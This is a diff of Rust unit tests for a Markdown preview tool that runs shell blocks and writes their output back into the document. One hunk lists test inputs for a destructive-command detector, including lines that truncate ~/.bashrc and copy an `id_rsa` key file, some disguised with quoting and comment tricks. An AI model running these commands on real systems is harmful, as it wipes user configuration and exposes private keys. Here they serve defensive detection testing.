-    /// exited 3 shows `hi` under the block and says the exit was bad.
-    #[test]
-    fn a_captured_run_shows_its_output_and_a_bad_exit_under_the_block() {
         let md = "```sh\necho hi; exit 3\n```\n";
-        let mut reg = crate::highlight::LangRegistry::new();
-
-        // Nothing has been run, so the document renders as it always did.
         let (before, _, runs) =
             render_markdown_full(md, Theme::default(), &mut reg, None, BlockOutputs::new());
         assert_eq!(runs.len(), 1);
-        let joined = |ls: &[Line<'static>]| -> String {
-            ls.iter()
-                .map(|l| {
-                    l.spans
-                        .iter()
-                        .map(|s| s.content.as_ref())
-                        .collect::<String>()
-                })
-                .collect::<Vec<_>>()
-                .join("\n")
-        };
         assert!(
-            !joined(&before).contains("Output"),
+            !all_text(&before).contains("Output"),
             "an unrun block has no box: {}",
-            joined(&before)
+            all_text(&before)
         );
 
         let mut outputs = BlockOutputs::new();
@@ -2739,22 +3201,18 @@ mod tests {
             },
         );
         let (after, _, _) = render_markdown_full(md, Theme::default(), &mut reg, None, outputs);
-        let text = joined(&after);
+        let text = all_text(&after);
         assert!(text.contains("Output"), "{text}");
         assert!(text.contains("hi"), "the captured output is shown: {text}");
         assert!(
             text.contains("exit 3"),
             "a non-zero exit is named, not just implied: {text}"
         );
-    }
 
-    /// A capture that gave up says so, and says the process did not.
-    #[test]
-    fn a_timed_out_capture_says_the_block_is_still_running() {
-        let md = "```sh {timeout=1}\nsleep 60\n```\n";
-        let mut reg = crate::highlight::LangRegistry::new();
+        // Timed-out capture records timeout attribute and notes the process was not killed.
+        let slow = "```sh {timeout=1}\nsleep 60\n```\n";
         let (_, _, runs) =
-            render_markdown_full(md, Theme::default(), &mut reg, None, BlockOutputs::new());
+            render_markdown_full(slow, Theme::default(), &mut reg, None, BlockOutputs::new());
         assert_eq!(runs[0].capture_timeout, Some(1), "{:?}", runs[0]);
         let mut outputs = BlockOutputs::new();
         outputs.insert(
@@ -2765,17 +3223,8 @@ mod tests {
                 timed_out: true,
             },
         );
-        let (after, _, _) = render_markdown_full(md, Theme::default(), &mut reg, None, outputs);
-        let text: String = after
-            .iter()
-            .map(|l| {
-                l.spans
-                    .iter()
-                    .map(|s| s.content.as_ref())
-                    .collect::<String>()
-            })
-            .collect::<Vec<_>>()
-            .join("\n");
+        let (after, _, _) = render_markdown_full(slow, Theme::default(), &mut reg, None, outputs);
+        let text = all_text(&after);
         assert!(text.contains("still running"), "{text}");
         assert!(
             text.contains("stopped waiting"),
@@ -2783,176 +3232,37 @@ mod tests {
         );
     }
 
-    /// `{persist}` writes exactly ONE output fence and replaces it on the
-    /// next run, never touching another fence (#354).
+    /// Persisted output fences write once, replace cleanly on rerun, refuse
+    /// stale/out-of-range block lines, leave unmarked fences intact, and keep CRLF (#354).
     #[test]
-    fn an_output_fence_is_written_once_and_then_replaced() {
+    fn replace_output_fence_writes_replaces_and_guards_stale_or_unmarked_fences() {
         let doc = "# T\n\n```sh\necho hi\n```\n\nprose after\n\n```sh\necho other\n```\n";
-        // The `sh` opener is line 2 (0-based), counting the heading and the
-        // blank line before it.
         let first = replace_output_fence(doc, 2, "hi\n").expect("the opener is a fence");
-        assert_eq!(
-            first.matches(OUTPUT_MARKER).count(),
-            1,
-            "exactly one output fence: {first}"
-        );
+        assert_eq!(first.matches(OUTPUT_MARKER).count(), 1, "{first}");
         assert!(first.contains("```text\nhi\n```"), "{first}");
-        assert!(
-            first.contains("prose after") && first.contains("echo other"),
-            "the rest of the document survives: {first}"
-        );
+        assert!(first.contains("prose after") && first.contains("echo other"));
 
-        // A second run REPLACES rather than stacking, and the other fence
-        // is still untouched.
         let second = replace_output_fence(&first, 2, "bye\n").expect("still a fence");
-        assert_eq!(
-            second.matches(OUTPUT_MARKER).count(),
-            1,
-            "still exactly one: {second}"
-        );
-        assert!(second.contains("bye"), "{second}");
-        assert!(
-            !second.contains("```text\nhi\n"),
-            "the old output is gone: {second}"
-        );
-        assert_eq!(
-            second.matches("echo other").count(),
-            1,
-            "the unrelated fence is untouched: {second}"
-        );
-    }
-
-    /// A line that is no longer a fence opener means the document moved
-    /// under the capture, and a write there would land on whatever now
-    /// occupies that line.
-    #[test]
-    fn a_stale_block_line_refuses_rather_than_writing_somewhere_else() {
-        let doc = "# T\n\nprose, not a fence\n\n```sh\necho hi\n```\n";
-        assert_eq!(
-            replace_output_fence(doc, 2, "hi\n"),
-            None,
-            "line 2 is prose now, so there is nothing to attach an output to"
-        );
-        assert_eq!(
-            replace_output_fence(doc, 99, "hi\n"),
-            None,
-            "and a line past the end is refused rather than appended to"
-        );
-    }
-
-    /// Output that itself contains a fence must not escape its own (#354).
-    ///
-    /// A command whose output mentions Markdown prints ``` and, with a
-    /// three-backtick wrapper, closes the fence croft just opened: the rest
-    /// of the capture becomes prose and the document's structure is wrong
-    /// from there down. The wrapper is widened past the longest backtick run
-    /// in the output, and the replace path finds a closer of any width.
-    #[test]
-    fn output_containing_a_fence_does_not_escape_it() {
-        let doc = "```sh\ncat README.md\n```\n\nprose after\n";
-        let printed = "here is a fence:\n```\nnested\n```\ndone\n";
-        let first = replace_output_fence(doc, 0, printed).expect("the opener is a fence");
-        assert!(
-            first.contains("````text"),
-            "the wrapper is wider than the output's own fence: {first}"
-        );
-        assert!(first.contains("nested"), "{first}");
-        assert!(
-            first.contains("prose after"),
-            "the document past the block survives: {first}"
-        );
-
-        // And the widened fence is still found and replaced next time.
-        let second = replace_output_fence(&first, 0, "quiet\n").expect("still a fence");
-        assert_eq!(
-            second.matches(OUTPUT_MARKER).count(),
-            1,
-            "the wide fence was replaced, not stacked: {second}"
-        );
-        assert!(!second.contains("nested"), "{second}");
-        assert!(second.contains("prose after"), "{second}");
-    }
-
-    /// A `~~~` line INSIDE a backtick block is content, not that block's
-    /// closer (#354 review).
-    ///
-    /// A runbook that heredocs a tilde-fenced snippet was having the output
-    /// fence injected into the middle of its shell script, stranding the
-    /// heredoc terminator and everything after it outside the block. A fence
-    /// is closed only by its own delimiter.
-    #[test]
-    fn a_tilde_line_inside_a_backtick_block_is_not_its_closer() {
-        let doc = "```sh\ncat <<EOF\n~~~\nsnippet\n~~~\nEOF\n```\n\nprose after\n";
-        let out = replace_output_fence(doc, 0, "done\n").expect("the opener is a fence");
-        assert!(
-            out.contains("cat <<EOF") && out.contains("EOF\n```"),
-            "the script survives whole, terminator included: {out}"
-        );
-        // The marker lands after the BLOCK's closer, not inside the heredoc.
-        let marker_at = out.find(OUTPUT_MARKER).expect("written");
-        let script_end = out.find("EOF\n```").expect("the block closes");
-        assert!(
-            marker_at > script_end,
-            "the output fence goes after the block, not into it: {out}"
-        );
-        assert!(out.contains("prose after"), "{out}");
-    }
-
-    /// A `~~~`-opened runnable fence is a fence (#354 review).
-    ///
-    /// It was refused, and refused with the WRONG reason: "the document
-    /// changed since the block ran", about a line that is a perfectly good
-    /// opener. The renderer never distinguished the delimiters, so those
-    /// blocks are runnable and their captures must be writable.
-    #[test]
-    fn a_tilde_opened_block_takes_an_output_fence() {
-        let doc = "~~~sh\necho hi\n~~~\n\nprose after\n";
-        let out = replace_output_fence(doc, 0, "FIRSTRUN\n").expect("`~~~` opens a fence too");
-        assert!(out.contains(OUTPUT_MARKER), "{out}");
-        // Pin the delimiter EXACTLY. This was
-        // `contains("~~~text") || contains("~~~~text")`, whose second arm is a
-        // substring case of its first — `"~~~text"` occurs inside `"~~~~text"`,
-        // so arm 1 is true whenever arm 2 is and the OR could only widen
-        // acceptance. It passed for a four-tilde fence, which is the
-        // wrong-delimiter case the message claims to reject (verified: both a
-        // three- and a four-tilde output satisfied the old form). The emitted
-        // fence is the block's own opener plus `text`, one determinate value,
-        // so an exact line match is available and an OR was never needed.
-        assert!(
-            out.lines().any(|l| l == "~~~text"),
-            "the output fence uses the block's own delimiter, exactly `~~~text`: {out}"
-        );
-        assert!(
-            !out.lines().any(|l| l == "~~~~text"),
-            "a four-tilde fence is the wrong delimiter for a `~~~` block: {out}"
-        );
-        assert!(out.contains("FIRSTRUN"), "{out}");
-        assert!(out.contains("prose after"), "{out}");
-
-        // And replacing it finds the tilde closer rather than giving up.
-        let second = replace_output_fence(&out, 0, "bye\n").expect("still a fence");
         assert_eq!(second.matches(OUTPUT_MARKER).count(), 1, "{second}");
         assert!(second.contains("bye"), "{second}");
-        assert!(
-            !second.contains("FIRSTRUN"),
-            "the previous capture was replaced, not kept: {second}"
-        );
-    }
+        assert!(!second.contains("```text\nhi\n"), "{second}");
+        assert_eq!(second.matches("echo other").count(), 1, "{second}");
 
-    /// A CRLF document keeps its line endings (#354 review).
-    ///
-    /// `split_inclusive('\n')` keeps the `\r`, so writing bare LF would
-    /// splice mixed endings into a file that had none - which git, diffs
-    /// and editors all notice, and which the user did not ask for.
-    #[test]
-    fn a_crlf_document_gets_crlf_back() {
-        let doc = "```sh\r\necho hi\r\n```\r\n\r\nprose after\r\n";
-        let out = replace_output_fence(doc, 0, "hi\n").expect("the opener is a fence");
-        let inserted: Vec<&str> = out
-            .lines()
-            .filter(|l| l.contains(OUTPUT_MARKER) || l.contains("text") || *l == "hi")
-            .collect();
-        assert!(!inserted.is_empty(), "{out}");
+        // Stale or out-of-range opener line refuses rather than writing elsewhere.
+        let moved = "# T\n\nprose, not a fence\n\n```sh\necho hi\n```\n";
+        assert_eq!(replace_output_fence(moved, 2, "hi\n"), None);
+        assert_eq!(replace_output_fence(moved, 99, "hi\n"), None);
+
+        // Unmarked hand-written following fence is left alone.
+        let hand = "```sh\necho hi\n```\n\n```text\nmine, not croft's\n```\n";
+        let out = replace_output_fence(hand, 0, "hi\n").expect("the opener is a fence");
+        assert!(out.contains("mine, not croft's"), "{out}");
+        assert_eq!(out.matches(OUTPUT_MARKER).count(), 1, "{out}");
+
+        // CRLF documents keep CRLF endings throughout.
+        let crlf = "```sh\r\necho hi\r\n```\r\n\r\nprose after\r\n";
+        let out = replace_output_fence(crlf, 0, "hi\n").expect("the opener is a fence");
+        assert!(out.lines().any(|l| l.contains(OUTPUT_MARKER)), "{out}");
         assert!(
             !out.split("\r\n").any(|seg| seg.contains('\n')),
             "every line ending is CRLF, none bare: {out:?}"
@@ -2960,42 +3270,47 @@ mod tests {
         assert!(out.contains("prose after"), "{out}");
     }
 
-    /// A hand-written fence below the block is not croft's to replace: only
-    /// a fence carrying the marker is.
+    /// Persisted output fences widen wrappers past backticks in captured output,
+    /// ignore `~~~` inside backtick heredocs, and emit/replace `~~~text` for
+    /// tilde-opened blocks (#354).
     #[test]
-    fn an_unmarked_following_fence_is_left_alone() {
-        let doc = "```sh\necho hi\n```\n\n```text\nmine, not croft's\n```\n";
-        let out = replace_output_fence(doc, 0, "hi\n").expect("the opener is a fence");
-        assert!(
-            out.contains("mine, not croft's"),
-            "a fence croft did not write survives: {out}"
-        );
-        assert_eq!(out.matches(OUTPUT_MARKER).count(), 1, "{out}");
-    }
+    fn replace_output_fence_handles_nested_fences_and_tilde_delimiters() {
+        // Output containing ``` widens the wrapper to ````text and replaces cleanly.
+        let doc = "```sh\ncat README.md\n```\n\nprose after\n";
+        let printed = "here is a fence:\n```\nnested\n```\ndone\n";
+        let first = replace_output_fence(doc, 0, printed).expect("the opener is a fence");
+        assert!(first.contains("````text"), "{first}");
+        assert!(first.contains("nested") && first.contains("prose after"));
+        let second = replace_output_fence(&first, 0, "quiet\n").expect("still a fence");
+        assert_eq!(second.matches(OUTPUT_MARKER).count(), 1, "{second}");
+        assert!(!second.contains("nested") && second.contains("prose after"));
 
-    /// A runnable's recorded row must survive the leading-blank trim.
-    ///
-    /// `first_line` is taken while the document is being built, and the
-    /// renderer then removes empty rows off the front. Images were shifted
-    /// to match and runnables were not, so a document that opens with an
-    /// empty block quote moved the fence up a row while the glyph's
-    /// recorded row stayed put, and a preview click landed one line off.
-    #[test]
-    fn a_runnables_row_survives_the_leading_blank_trim() {
-        // `>` alone renders as an empty row, which the front trim removes.
-        let md = ">\n\n```sh\necho one\n```\n";
-        let mut reg = crate::highlight::LangRegistry::new();
-        let (lines, _, runs) =
-            render_markdown_full(md, Theme::default(), &mut reg, None, BlockOutputs::new());
-        assert_eq!(runs.len(), 1, "{runs:?}");
-        let row = &lines[runs[0].first_line];
-        assert_eq!(
-            row.spans[0].content.as_ref(),
-            RUN_GLYPH,
-            "the recorded row must be the row the glyph is painted on: {row:?}"
+        // `~~~` inside a backtick block is content, not that block's closer.
+        let heredoc = "```sh\ncat <<EOF\n~~~\nsnippet\n~~~\nEOF\n```\n\nprose after\n";
+        let out = replace_output_fence(heredoc, 0, "done\n").expect("the opener is a fence");
+        let marker_at = out.find(OUTPUT_MARKER).expect("written");
+        let script_end = out.find("EOF\n```").expect("the block closes");
+        assert!(
+            marker_at > script_end && out.contains("cat <<EOF") && out.contains("prose after"),
+            "output fence must go after the backtick block: {out}"
         );
-        let text: String = row.spans.iter().map(|s| s.content.as_ref()).collect();
-        assert!(text.contains("echo one"), "{text:?}");
+
+        // `~~~`-opened block takes an exact `~~~text` (not `~~~~text`) fence and replaces cleanly.
+        let tilde = "~~~sh\necho hi\n~~~\n\nprose after\n";
+        let out = replace_output_fence(tilde, 0, "FIRSTRUN\n").expect("`~~~` opens a fence too");
+        assert!(out.contains(OUTPUT_MARKER), "{out}");
+        assert!(
+            out.lines().any(|l| l == "~~~text"),
+            "output fence uses exact `~~~text`: {out}"
+        );
+        assert!(
+            !out.lines().any(|l| l == "~~~~text"),
+            "four-tilde fence is the wrong delimiter for a `~~~` block: {out}"
+        );
+        assert!(out.contains("FIRSTRUN") && out.contains("prose after"));
+        let second = replace_output_fence(&out, 0, "bye\n").expect("still a fence");
+        assert_eq!(second.matches(OUTPUT_MARKER).count(), 1, "{second}");
+        assert!(second.contains("bye") && !second.contains("FIRSTRUN"));
     }
 
     /// The matcher's positives include the canonical install-script and
@@ -3030,24 +3345,16 @@ mod tests {
             // Fail-open: a quote left open makes the rescan read `#` as text.
             "echo don't # > ~/.bashrc",
             // A `\` continuation JOINS the lines, so the `#` opening the
-            // next physical line is mid-word and not a comment. `sh`, `bash`
-            // and `zsh` all write the file for this one.
+            // next physical line is mid-word and not a comment.
             "echo a\\\n#x > /tmp/y",
-            // `=` and `-` do NOT end a word, so these `#`s are mid-token and
-            // the redirect is real. `sh` writes the file for both.
-            // `>&` is bash and zsh's synonym for `&>`: this TRUNCATES the
-            // file. An 18-byte target went to 1 byte under bash.
+            // `>&` is bash/zsh synonym for `&>` (truncates file).
             "echo '' >& ~/.bashrc",
             "cp id_rsa >& /tmp/out",
-            // The digits must run to a word boundary: `>&2x` writes `./2x`.
+            // Digits must run to a word boundary: `>&2x` writes `./2x`.
             "echo overwritten >&2x",
             "echo x >&12ab",
-            // Only a SINGLE `>` may precede a dup: zsh reads `>>&2` as
-            // append-both-streams to the file `./2`.
+            // Only a SINGLE `>` may precede a dup: zsh reads `>>&2` as file `./2`.
             "echo appended >>&2",
-            // The two passes can only ADD a flag, never clear one: an
-            // unterminated quote makes pass 1 give up, and the quote-blind
-            // rescan then sees the `#` as text rather than a comment.
             "echo \" # > /tmp/y",
             "echo a=#x > /tmp/y",
             "echo a-#x > /tmp/y",
@@ -3064,8 +3371,6 @@ mod tests {
             "echo hello",
             "python3 -m http.server",
             "cargo test 2>&1 | tail",
-            // The paired control: `&` followed by a DIGIT is a real
-            // descriptor dup and writes no file.
             "echo a >&2",
             "exec 2>&-",
             "echo a >&2 && echo done",
@@ -3077,44 +3382,17 @@ mod tests {
             "echo \"a > b\"",
             "make >/dev/null 2>&1",
             "echo hi # writes > nothing\necho done",
-            // A SPACE before the backslash ends the word, so the `#` on the
-            // next line really does start a comment. Paired with the
-            // positive above so the continuation rule cannot be
-            // over-applied: the two differ by exactly that space.
+            // A space before backslash ends the word, so `#` opens a comment.
             "echo a \\\n#x > /tmp/y",
-            // A shell operator ends a word, so a `#` straight after one opens
-            // a comment and the `>` behind it never runs. Probed against `sh`
-            // with a control (the same line without the `#`) that does write.
             "echo a|#x > /tmp/y",
             "echo a;#x > /tmp/y",
             "echo a &#x > /tmp/y",
             "echo a)#x > /tmp/y",
-            // A `>` genuinely inside a multi-line string writes nothing, and
-            // `sh` agrees. Nothing pinned this direction before.
             "echo \"open\necho x > ~/.bashrc\nmore\"",
             "if [ 3 -gt 2 ]; then echo yes; fi",
         ] {
             assert!(!looks_destructive(ok), "{ok:?} is ordinary");
         }
-    }
-
-    #[test]
-    fn fenced_rust_block_gets_tree_sitter_colours() {
-        let lines = render("```rust\nfn main() {}\n```");
-        let code_line = lines
-            .iter()
-            .find(|l| text_of(l).contains("fn main"))
-            .expect("the code line must render");
-        let keyword = code_line
-            .spans
-            .iter()
-            .find(|s| s.content.as_ref().trim() == "fn")
-            .expect("the fn keyword must be its own span");
-        assert_eq!(
-            keyword.style.fg,
-            Some(Color::Rgb(0xB4, 0x8E, 0xAD)),
-            "the fenced block must carry the editor's keyword colour"
-        );
     }
 
     /// The colour the preview gives `word` on the code line containing
@@ -3131,10 +3409,12 @@ mod tests {
             .fg
     }
 
-    /// #1642: rustdoc and mdBook attributes after a comma, and Pandoc's
-    /// braces, are not part of the language.
+    /// Fence info parsing resolves language aliases, rustdoc/mdBook comma
+    /// attributes, and Pandoc braces, and rejects unknown or bare-attribute tags (#1642).
     #[test]
-    fn fence_attributes_do_not_hide_the_language() {
+    fn lang_for_fence_resolves_names_and_attributes_and_rejects_unknown() {
+        assert_eq!(lang_for_fence("codeql"), Some(LangKind::Ql));
+        assert_eq!(lang_for_fence("ql"), Some(LangKind::Ql));
         for info in [
             "rust,ignore",
             "rust,no_run",
@@ -3156,14 +3436,31 @@ mod tests {
             assert_eq!(lang_for_fence(info), Some(LangKind::Python), "{info}");
         }
         assert_eq!(lang_for_fence("{r, echo=FALSE}"), lang_for_fence("r"));
+        for info in [
+            "",
+            "text",
+            "text,ignore",
+            "{}",
+            "{.}",
+            "{#example}",
+            "{#example linenos=true}",
+            ",rust",
+            "nosuchlang,rust",
+        ] {
+            assert_eq!(lang_for_fence(info), None, "{info:?}");
+        }
     }
 
-    /// The issue's chapter: each block is coloured like the same block
-    /// tagged with the bare language.
+    /// Fenced code blocks apply tree-sitter keyword colours for bare languages
+    /// and attribute-bearing tags, while unknown languages stay uncoloured (#1642).
     #[test]
-    fn the_preview_colours_fences_that_carry_attributes() {
+    fn fenced_code_blocks_apply_tree_sitter_colours_with_or_without_attributes() {
         let rust = fence_keyword_colour("rust", "fn main() {}", "fn");
-        assert!(rust.is_some(), "a plain rust fence is coloured");
+        assert_eq!(
+            rust,
+            Some(Color::Rgb(0xB4, 0x8E, 0xAD)),
+            "fenced rust block carries the editor's keyword colour"
+        );
         for info in ["rust,ignore", "rust,no_run"] {
             assert_eq!(
                 fence_keyword_colour(info, "fn main() {}", "fn"),
@@ -3180,25 +3477,6 @@ mod tests {
                 "{info}"
             );
         }
-    }
-
-    /// Negative: fences with no language, or one croft does not know, stay
-    /// plain, attributes or not.
-    #[test]
-    fn fences_without_a_known_language_stay_plain() {
-        for info in [
-            "",
-            "text",
-            "text,ignore",
-            "{}",
-            "{.}",
-            "{#example}",
-            "{#example linenos=true}",
-            ",rust",
-            "nosuchlang,rust",
-        ] {
-            assert_eq!(lang_for_fence(info), None, "{info:?}");
-        }
         assert_eq!(
             fence_keyword_colour("text,ignore", "fn main() {}", "fn"),
             None
@@ -3206,320 +3484,9 @@ mod tests {
     }
 
     #[test]
-    fn lists_nest_with_indentation_and_ordered_counters() {
-        let lines = render("- top\n  - inner\n\n1. first\n2. second");
-        let text = all_text(&lines);
-        assert!(text.contains("\u{2022} top"), "got:\n{text}");
-        assert!(text.contains("  \u{2022} inner"), "got:\n{text}");
-        assert!(text.contains("1. first"), "got:\n{text}");
-        assert!(text.contains("2. second"), "got:\n{text}");
-    }
-
-    #[test]
-    fn task_list_markers_render_as_checkboxes() {
-        let text = all_text(&render("- [x] done\n- [ ] todo"));
-        assert!(text.contains("\u{2611} done"), "got:\n{text}");
-        assert!(text.contains("\u{2610} todo"), "got:\n{text}");
-    }
-
-    #[test]
-    fn blockquote_carries_the_bar_prefix() {
-        let text = all_text(&render("> quoted wisdom"));
-        assert!(text.contains("\u{258e} quoted wisdom"), "got:\n{text}");
-    }
-
-    /// #1386: a GitHub alert opens with a title row in its colour, the bar
-    /// takes that colour, the body reads as plain text, and the `[!KIND]`
-    /// marker is gone.
-    #[test]
-    fn a_github_alert_draws_a_coloured_title_row_without_its_marker() {
-        let lines = render("> [!WARNING]\n> text");
-        let rows: Vec<String> = lines.iter().map(text_of).collect();
-        assert_eq!(rows, ["\u{258e} \u{ea6c} Warning", "\u{258e} text"]);
-        // One cell per glyph: the icon must not push the title right.
-        assert_eq!(cells(&rows[0]), 11);
-        let warning = Theme::default().ui(Color::Rgb(0xcc, 0xa7, 0x00));
-        for line in &lines {
-            assert_eq!(line.spans[0].style.fg, Some(warning), "bar of {line:?}");
-        }
-        let title = lines[0].spans[1].style;
-        assert_eq!(title.fg, Some(warning));
-        assert!(title.add_modifier.contains(Modifier::BOLD));
-        let body = lines[1].spans[1].style;
-        assert!(!body.add_modifier.contains(Modifier::ITALIC), "{body:?}");
-        for (marker, title) in [
-            ("NOTE", "Note"),
-            ("TIP", "Tip"),
-            ("IMPORTANT", "Important"),
-            ("CAUTION", "Caution"),
-        ] {
-            let rows: Vec<String> = render(&format!("> [!{marker}]\n> body"))
-                .iter()
-                .map(text_of)
-                .collect();
-            assert!(rows[0].ends_with(&format!(" {title}")), "{rows:?}");
-            assert_eq!(rows[1..], ["\u{258e} body"], "{marker}");
-        }
-    }
-
-    /// #1386 negative: a plain quote, and one whose `[!KIND]` GitHub does
-    /// not know, stay muted quotes that keep every word.
-    #[test]
-    fn a_plain_quote_or_an_unknown_alert_kind_stays_a_plain_quote() {
-        for (md, row) in [
-            ("> quoted wisdom", "\u{258e} quoted wisdom"),
-            ("> [!UNKNOWN]\n> text", "\u{258e} [!UNKNOWN] text"),
-        ] {
-            let lines = render(md);
-            let rows: Vec<String> = lines.iter().map(text_of).collect();
-            assert_eq!(rows, [row]);
-            assert_eq!(lines[0].spans[0].style.fg, Some(Theme::default().ui(DIM)));
-            let body = lines[0].spans[1].style;
-            assert!(body.add_modifier.contains(Modifier::ITALIC), "{md:?}");
-        }
-    }
-
-    /// #1386 review: the rows a code block or a table builds itself keep the
-    /// alert's bar, so they stay inside the callout, and a runnable fence's
-    /// play glyph still takes the row's first cell, where a click on it is
-    /// looked for.
-    #[test]
-    fn code_and_table_rows_inside_an_alert_keep_its_bar() {
-        let warning = Theme::default().ui(Color::Rgb(0xcc, 0xa7, 0x00));
-        let lines = render(
-            "> [!WARNING]\n> ```rust\n> let x = 1;\n> ```\n>\n> | a | b |\n> | - | - |\n> | 1 | 2 |",
-        );
-        let rows: Vec<String> = lines.iter().map(text_of).collect();
-        let row = |needle: &str| {
-            lines
-                .iter()
-                .find(|l| text_of(l).contains(needle))
-                .unwrap_or_else(|| panic!("{needle:?} in {rows:?}"))
-        };
-        assert_eq!(text_of(row("let x = 1;")), "\u{258e} \u{258e} let x = 1;");
-        for needle in [
-            "let x = 1;",
-            "a \u{2502} b",
-            "\u{2500}\u{253c}\u{2500}",
-            "1 \u{2502} 2",
-        ] {
-            assert_eq!(row(needle).spans[0].style.fg, Some(warning), "{needle:?}");
-        }
-        let run = render("> [!TIP]\n> ```sh\n> make dev\n> ```");
-        let first = run
-            .iter()
-            .find(|l| text_of(l).contains("make dev"))
-            .expect("code row");
-        assert_eq!(first.spans[0].content.as_ref(), RUN_GLYPH, "{first:?}");
-        assert_eq!(text_of(first), format!("{RUN_GLYPH}\u{258e} make dev"));
-    }
-
-    #[test]
-    fn table_columns_pad_to_the_widest_cell() {
-        let lines = render("| name | value |\n| --- | --- |\n| a | long-value |\n| bbbb | c |");
-        let text = all_text(&lines);
-        assert!(text.contains("name \u{2502} value"), "got:\n{text}");
-        assert!(
-            text.contains("a    \u{2502} long-value"),
-            "cells must pad to the widest column; got:\n{text}"
-        );
-        assert!(
-            text.contains("\u{2500}\u{253c}\u{2500}"),
-            "a rule must separate the header; got:\n{text}"
-        );
-    }
-
-    #[test]
-    fn table_columns_follow_the_delimiter_row_alignment() {
-        // #861: `---:` right-aligns, `:---:` centres (the odd cell of slack
-        // on the right), and `:---` and `---` stay on the left.
-        let lines = render(
-            "| item | amount | note | kind |\n\
-             | :--- | ---: | :---: | --- |\n\
-             | rent | 1200 | due | x |\n\
-             | tea | 5 | ok, paid | yy |",
-        );
-        let rows: Vec<String> = lines.iter().map(text_of).collect();
-        let row = |first: &str| {
-            rows.iter()
-                .find(|r| r.starts_with(first))
-                .unwrap_or_else(|| panic!("no row starting {first:?} in {rows:#?}"))
-                .clone()
-        };
-        assert_eq!(
-            row("item"),
-            "item \u{2502} amount \u{2502}   note   \u{2502} kind"
-        );
-        assert_eq!(
-            row("rent"),
-            "rent \u{2502}   1200 \u{2502}   due    \u{2502} x   "
-        );
-        assert_eq!(
-            row("tea"),
-            "tea  \u{2502}      5 \u{2502} ok, paid \u{2502} yy  "
-        );
-    }
-
-    #[test]
-    fn a_wide_character_row_keeps_its_separators_in_line() {
-        // #861: `食費` is two characters but four cells; padding by
-        // character count put this row's `│` two columns right of the rest.
-        let lines =
-            render("| category | amount |\n| --- | ---: |\n| 食費 (food) | 300 |\n| rent | 1200 |");
-        let seams: Vec<(String, usize)> = lines
-            .iter()
-            .map(text_of)
-            .filter_map(|t| {
-                let at = t.find(['\u{2502}', '\u{253c}'])?;
-                Some((t.clone(), cells(&t[..at])))
-            })
-            .collect();
-        assert_eq!(seams.len(), 4, "header, rule and two rows: {seams:#?}");
-        assert!(
-            seams.iter().all(|(_, col)| *col == seams[0].1),
-            "every row's seam must sit on the same screen column: {seams:#?}"
-        );
-        let widths: Vec<usize> = seams.iter().map(|(t, _)| cells(t)).collect();
-        assert!(
-            widths.iter().all(|w| *w == widths[0]),
-            "every row must end on the same column: {seams:#?}"
-        );
-    }
-
-    #[test]
-    fn a_wide_character_cell_is_padded_by_screen_cells() {
-        // #861, read off the rendered text alone: `食費 (food)` is nine
-        // characters but eleven cells, so its column is eleven cells wide
-        // and every shorter cell is padded out to it.
-        let lines =
-            render("| category | amount |\n| --- | --- |\n| 食費 (food) | 300 |\n| rent | 1200 |");
-        let rows: Vec<String> = lines
-            .iter()
-            .map(text_of)
-            .filter(|t| t.contains('\u{2502}'))
-            .collect();
-        assert_eq!(
-            rows,
-            [
-                "category    \u{2502} amount",
-                "食費 (food) \u{2502} 300   ",
-                "rent        \u{2502} 1200  ",
-            ]
-        );
-    }
-
-    #[test]
-    fn a_combining_mark_takes_no_cell_in_a_table() {
-        // #861 guard, the other way round from a wide character: `café`
-        // spelled with a combining accent is five characters but four
-        // cells, and must not be padded as five.
-        let lines = render("| name | n |\n| --- | --- |\n| cafe\u{301} | 1 |\n| tea | 2 |");
-        let rows: Vec<String> = lines
-            .iter()
-            .map(text_of)
-            .filter(|t| t.contains('\u{2502}'))
-            .collect();
-        assert_eq!(
-            rows,
-            [
-                "name \u{2502} n",
-                "cafe\u{301} \u{2502} 1",
-                "tea  \u{2502} 2",
-            ]
-        );
-    }
-
-    #[test]
-    fn a_missing_cell_in_an_aligned_column_is_blank_padding() {
-        // #861 guard: a row that stops short leaves a blank cell as wide as
-        // its column, whatever the column's alignment, so the seams of the
-        // rows below do not move.
-        let lines = render("| a | b |\n| --- | ---: |\n| x |\n| yy | 12 |");
-        let rows: Vec<String> = lines
-            .iter()
-            .map(text_of)
-            .filter(|t| t.contains('\u{2502}'))
-            .collect();
-        assert_eq!(rows, ["a  \u{2502}  b", "x  \u{2502}   ", "yy \u{2502} 12"]);
-    }
-
-    #[test]
-    fn a_tables_alignment_does_not_carry_into_the_next_table() {
-        // #861 guard: the delimiter row's alignment belongs to its own
-        // table. A plain table after a right-aligned one is left-aligned.
-        let lines =
-            render("| n |\n| ---: |\n| 1 |\n| 100 |\n\ntext\n\n| m |\n| --- |\n| 1 |\n| 100 |");
-        let rows: Vec<String> = lines.iter().map(text_of).collect();
-        let ones: Vec<&String> = rows.iter().filter(|r| r.trim() == "1").collect();
-        assert_eq!(
-            ones,
-            ["  1", "1  "],
-            "right-aligned in the first table, left in the second: {rows:#?}"
-        );
-    }
-
-    #[test]
-    fn links_underline_and_rules_draw() {
-        let lines = render("see [the docs](https://example.com)\n\n---");
-        let link = lines[0]
-            .spans
-            .iter()
-            .find(|s| s.content.as_ref() == "the docs")
-            .expect("link text must render");
-        assert!(link.style.add_modifier.contains(Modifier::UNDERLINED));
-        assert!(all_text(&lines).contains(&"\u{2500}".repeat(RULE_COLS)));
-    }
-
-    /// #1385: YAML or TOML front matter is metadata for the site generator,
-    /// hidden as VS Code's preview hides it, not a rule, a run-on paragraph
-    /// and a setext heading. The body's lines still map to their source for
-    /// scroll sync.
-    #[test]
-    fn front_matter_is_hidden_and_the_body_keeps_its_source_lines() {
-        let rule = "\u{2500}".repeat(RULE_COLS);
-        let md = "---\ntitle: Release notes\ndate: 2026-10-01\ntags: [a, b]\n---\n\n\
-                  Body text.\n\n## What's new\n";
-        let mut reg = LangRegistry::new();
-        let (lines, _, _, map, _) =
-            render_markdown_mapped(md, Theme::default(), &mut reg, None, BlockOutputs::new());
-        let text = all_text(&lines);
-        assert_eq!(text_of(&lines[0]), "Body text.", "{text}");
-        assert!(text.contains("What's new"), "{text}");
-        for absent in ["title", "2026-10-01", "tags", rule.as_str()] {
-            assert!(!text.contains(absent), "{absent:?} rendered: {text}");
-        }
-        assert_eq!(built_line_for_source(&map, 6), Some(0), "{map:?}");
-
-        let text = all_text(&render(
-            "+++\ntitle = \"Hugo\"\ndraft = false\n+++\n\nBody.\n",
-        ));
-        assert_eq!(text.trim(), "Body.");
-    }
-
